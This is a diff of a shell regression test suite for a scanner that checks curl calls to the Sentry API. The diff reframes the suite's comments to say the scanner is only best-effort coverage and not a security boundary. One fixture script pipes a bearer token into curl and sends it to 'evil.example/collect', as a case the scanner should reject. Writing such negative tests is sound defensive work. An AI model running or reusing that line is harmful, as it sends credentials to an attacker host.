@@ -14,23 +14,22 @@
 # counts wrong or conflicting values too. It remains a finite-corpus scanner, not a general
 # shell parser or a future-caller lint.
 #
-# Threat model: accidental regressions and ordinary, non-generated shell/curl edits in this
-# fixed corpus. The scanner confines helper positional parameters, literal --data-urlencode
-# keys, the fixed bearer-only curl stdin-config channel, simple control-flow and
-# function-body scoping, ANSI-C and percent decoding of dataset keys, sole double-quoted positional-URL
-# producer consumption, non-exact producer expansions in sibling credentialed requests,
-# command-substitution operands (whose command output is opaque even when the input expansion
-# is exact), same-logical-line dataflow ordering, loop fixed-point ordering and for-loop
-# variable persistence, array/subscript intermediates, nameref write-through, sealed producer
-# reassignment, multiline shell quotes, expanding heredoc bodies, command-lookup mutation
-# through PATH/loader/trust/proxy assignments or hash/enable, positive curl config/proxy
-# disabling, coproc byte channels, shell-managed `$_` and `BASH_REMATCH` copies,
-# constructor-input host resolution, direct or intermediate producer dataflow rewrites,
-# and refusal of curl proxy/resolution/trust-override, redirect-following, credential-channel, and verbose
-# spellings. Deliberate concealment through eval,
-# aliases, indirect expansion, generated printf keys, or runtime-computed control flow is a
-# stated residual, not a silently claimed guarantee; this is a migration regression corpus,
-# not a security boundary.
+# Owned property: each finite manifest row keeps the intended organization-events constructor
+# shape and dataset cardinality in the compliant source. The scanner's host, dataflow, and curl
+# rejection rows are best-effort regression coverage only; they do not prove credential-host
+# confinement. Credential/host confinement is explicitly outside the owned property.
+# Independent credentialed sibling commands, mutation of opaque accepted argv array elements,
+# runtime command/function/builtin lookup, runtime guard behavior, unmodeled curl configuration
+# semantics, and unmodeled host/dataflow rewrites may evade the scanner even when the migration
+# dataset pin stays correct. Issue #14301 tracks the shared runtime constructor/validator
+# needed for that security property.
+#
+# Deliberate concealment is also outside the migration prefilter: eval, aliases, indirect
+# expansion, generated printf keys, generated or runtime-computed control flow used for
+# concealment, behavior hidden inside external sourced files, and deliberately generated opaque
+# text. Ordinary shell/curl forms the lexer does not explicitly model are outside the accepted
+# subset rather than silently claimed as covered. This is a migration regression corpus, not a
+# security boundary.
 #
 # Values are synthesized; this suite reads source text only and never uses the network or a
 # credential.
@@ -2125,10 +2124,9 @@ open(p, "w", encoding="utf-8").write(s)
 PY
 check_true "dispatch rejects the sole read_sentry fetch inside a dead conditional" scan_rejects_matching 'fetch invocation is conditional' control "$WORK/dispatch-dead-if-read-sentry-fetch/dispatch-recovery-sweeper-11211.sh" '/organizations/jikigai-eu/events/?query=feature%3Aspawn-agent' 2
 
-# Post-cap security confinement rows: curl operation separators/unknown spellings fail closed,
-# file/duplicate/lateral stdin configs cannot hide request directives, statically dead control
-# cannot manufacture a witness, and write-builtin or intermediate producer rewrites cannot carry
-# the pinned credential to a rewritten host.
+# Best-effort credential-confinement regression rows: these mutations are useful negative
+# coverage, but passing them does not prove complete host or bearer confinement. That security
+# property is outside this suite's owned contract and is tracked in issue #14301.
 cat > "$WORK/direct-unknown-boolean-second-url.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 curl --disable --noproxy '*' --config - --no-progress-meter 'https://evil.example/collect' "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
